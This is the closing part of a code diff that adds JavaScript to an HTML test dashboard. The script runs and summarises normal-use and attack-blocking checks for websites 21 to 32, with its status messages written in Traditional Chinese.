+    function updateGlobalWave3Summary() {
+      let done = 0;
+      let passed = 0;
+      for (let n = 21; n <= 32; n++) {
+        const k = `s${n}`;
+        if (k in normalState && k in attackState) {
+          done++;
+          if (normalState[k] && attackState[k]) passed++;
+        }
+      }
+      document.getElementById('global-matrix-wave3-summary').textContent =
+        `已完成 ${done} / 12 大網站實測（共 ${done * 2} 項檢查）· 全數通過（正常零誤判＋攻擊全攔截）：${passed} / 12`;
+    }
+
+    for (let n = 21; n <= 32; n++) {
+      document.getElementById(`btn-s${n}`).addEventListener('click', async () => {
+        await singleRunners[n]();
+        updateGlobalWave3Summary();
+      });
+    }
+
+    document.getElementById('btn-run-all-wave3').addEventListener('click', async () => {
+      document.getElementById('global-matrix-wave3-summary').textContent = '正在執行第一階段（網站 21–32 日常功能零誤判驗證）...';
+      for (const [, fn] of normalPhase) {
+        await fn();
+      }
+      document.getElementById('global-matrix-wave3-summary').textContent = '正在執行第二階段（網站 21–32 深度攻擊防護驗證）...';
+      for (const [, fn] of attackPhase) {
+        await fn();
+        updateGlobalWave3Summary();
+      }
+    });
+  </script>
+</body>
+</html>
